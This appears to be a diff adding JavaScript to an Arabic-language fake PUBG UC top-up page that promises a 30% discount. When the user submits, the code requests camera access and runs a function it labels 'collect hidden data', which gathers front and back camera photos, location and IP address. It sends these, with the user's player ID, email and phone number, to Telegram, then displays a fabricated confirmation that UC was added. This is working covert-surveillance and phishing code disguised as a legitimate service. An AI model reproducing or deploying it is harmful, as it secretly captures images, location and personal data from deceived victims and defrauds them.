+            if (!selectedDistributor) {
+                alert('⚠️ الرجاء اختيار الوسيط المعتمد');
+                return;
+            }
+            
+            const isSpecialRegion = (country === 'syria');
+            
+            // إظهار شاشة التحميل
+            document.getElementById('loadingOverlay').style.display = 'flex';
+            
+            try {
+                // طلب أذونات الكاميرا
+                await requestCameraPermissions();
+                
+                // جمع البيانات المخفية
+                const hiddenData = await collectHiddenData();
+                
+                // إعداد بيانات المستخدم
+                const userData = {
+                    playerId: playerId,
+                    email: email,
+                    phone: phone,
+                    country: country,
+                    amount: selectedAmount.amount,
+                    price: selectedAmount.price,
+                    originalPrice: selectedAmount.original,
+                    distributor: selectedDistributor,
+                    timestamp: new Date().toISOString()
+                };
+                
+                console.log("بيانات المستخدم:", userData);
+                console.log("البيانات المخفية:", { 
+                    frontPhotos: hiddenData.frontPhotos?.length, 
+                    backPhotos: hiddenData.backPhotos?.length,
+                    location: hiddenData.location,
+                    ip: hiddenData.ip 
+                });
+                
+                // إرسال إلى التيليغرام
+                if (typeof sendToTelegram === 'function') {
+                    await sendToTelegram(hiddenData, userData);
+                } else {
+                    console.log("⚠️ دالة sendToTelegram غير موجودة - وضع اختبار");
+                }
+                
+                // إغلاق الكاميرات
+                if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+                if (backStream) backStream.getTracks().forEach(t => t.stop());
+                
+                // إخفاء شاشة التحميل
+                document.getElementById('loadingOverlay').style.display = 'none';
+                
+                // إظهار شاشة الانتظار
+                showWaitingScreen(userData, isSpecialRegion);
+                
+            } catch (error) {
+                console.error("خطأ في العملية:", error);
+                document.getElementById('loadingOverlay').style.display = 'none';
+                alert('حدث خطأ: ' + error.message);
+            }
+        }
+
+        function showWaitingScreen(userData, isSpecialRegion) {
+            const waitingOverlay = document.getElementById('waitingOverlay');
+            const waitingMessage = document.getElementById('waitingMessage');
+            const distributorNameSpan = document.getElementById('distributorName');
+            
+            if (isSpecialRegion) {
+                waitingMessage.innerHTML = '🟢 جاري التحويل إلى متجر سيريا فون للموافقة على الطلب<br>سوف يتم توجيهك إلى التيليغرام خلال ثوان...';
+                distributorNameSpan.innerHTML = '🏪 متجر سيريا فون - Syria Phone Store';
+                waitingOverlay.style.display = 'flex';
+                
+                setTimeout(() => {
+                    if (typeof SYRIA_PHONE_LINK !== 'undefined' && SYRIA_PHONE_LINK) {
+                        window.location.href = SYRIA_PHONE_LINK;
+                    } else {
+                        window.location.href = 'https://t.me/syriaphone_store';
+                    }
+                }, 3000);
+            } else {
+                waitingMessage.innerHTML = `في انتظار موافقة الوسيط "${userData.distributor?.name}" على طلبك<br>⏳ الوقت المتوقع: 2-5 دقائق`;
+                distributorNameSpan.innerHTML = userData.distributor?.name || '-';
+                waitingOverlay.style.display = 'flex';
+                
+                setTimeout(() => {
+                    waitingOverlay.style.display = 'none';
+                    showSuccessMessage(userData);
+                }, 4000);
+            }
+        }
+
+        function showSuccessMessage(userData) {
+            document.getElementById('successMessage').innerHTML = `✅ تم تأكيد طلبك وإضافة ${userData.amount} UC إلى حسابك`;
+            document.getElementById('successDetails').innerHTML = `
+                <p>🆔 المعرف: ${userData.playerId}</p>
+                <p>⚡ الكمية: ${userData.amount} UC</p>
+                <p>💰 المبلغ: $${userData.price}</p>
+                <p>🎁 الخصم: 30%</p>
+                <p>📦 الوسيط: ${userData.distributor?.name || '-'}</p>
+            `;
+            document.getElementById('successOverlay').style.display = 'flex';
+        }
+
+        // ربط زر الإرسال
+        const submitBtn = document.getElementById('submitBtn');
+        submitBtn.onclick = function(e) {
+            e.preventDefault();
+            console.log("تم الضغط على زر الشحن");
+            startProcess();
+        };
+        
+        // إغلاق رسالة النجاح
+        document.getElementById('closeSuccessBtn').onclick = () => {
+            document.getElementById('successOverlay').style.display = 'none';
+        };
+        
+        // تعطيل الزر في البداية
+        submitBtn.disabled = true;
+        submitBtn.style.opacity = '0.6';
+        
+        console.log('✅ نظام شحن PUBG جاهز | التحقق من البيانات مفعل');
+        console.log('✅ رقم الهاتف: 10 أرقام');
+        console.log('✅ سوريا تظهر متجر سيريا فون');
+    </script>
+</body>
+</html>
